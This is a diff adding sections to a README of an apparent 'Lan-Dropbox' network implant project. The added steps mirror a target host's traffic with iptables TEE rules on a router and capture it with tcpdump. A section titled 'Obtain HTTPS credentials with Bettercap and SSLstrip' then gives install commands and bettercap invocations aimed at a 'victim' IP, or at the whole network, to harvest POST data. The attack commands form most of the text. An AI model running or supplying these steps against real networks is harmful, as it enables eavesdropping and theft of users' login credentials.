@@ -295,11 +295,69 @@ In firefox proxy configuration is pretty simple, open Edit > Preferences > Advan
 opkg update
 opkg install iptables-mod-tee
 ```
+### Run the following iptables command to "redirect copy of each IP-packet (-s) from the interface (-o) to the ap-IP (-gateway)"
+```console
+iptables -A POSTROUTING -t mangle -o br-lan ! -s 192.168.9.121 -j TEE --gateway 192.168.9.183
+```
+### Run the following command to "redirect copy of each packet by-IP (-d) from the interface (-o) to ap-IP (-gateway)"
+```console
+iptables -A PREROUTING -t mangle -i br-lan ! -d 192.168.9.121 -j TEE --gateway 192.168.9.183
+```
+### Capture traffic in Wireshark with the following filter applied:
+```console
+(ip.src == 192.168.9.121) || (ip.dst == 192.168.9.121)
+```
+![](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/wire.png)
 
+## Capturing communication with tcpdump:
+### SSH on the router and install "tcpdump" with the following command:
+```console
+opkg update
+opkg install tcpdump
+```
+### Execute the following command to listen in the interface (-i) and save the information captured in a file (-w) and with details while doing it (-v).
+```console
+tcpdump -i any -v -w pcap.cap
+```
+Open the pcap.cap file with Wireshark for further analysis.
 
+# Obtain HTTPS credentials with Bettercap and SSLstrip
+### Installation of dependencies
+```console
+apt-get install build-essential ruby-dev libpcap-dev
+```
+### Clone the repository
+```console
+git clone https://github.com/evilsocket/bettercap
+```
+### Position ourselves in the project folder
+```console
+cd bettercap
+```
+### Build the gems.
+```console
+gem build bettercap.gemspec
+```
+### Install the gems
+```console
+gem install bettercap*.gem
+```
+### Open a terminal and write:
+```console
+bettercap
+```
+We should see all devices connected to our network, IP 192.168.100.251.
+![](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/better.png)
 
+```console
+bettercap -T [IP VÍCTIMA] --proxy -P POST
+```
+In my case it would be as follows: `bettercap -T 192.168.100.251 -proxy -P POST`
 
-
+Si queremos que el ataque se realice a toda la red, simplemente no especificamos la IP de la víctima, y comenzará a captura todo el tráfico de red.
+```console
+bettercap -T --proxy -P POST
+```
 
 
 ```console
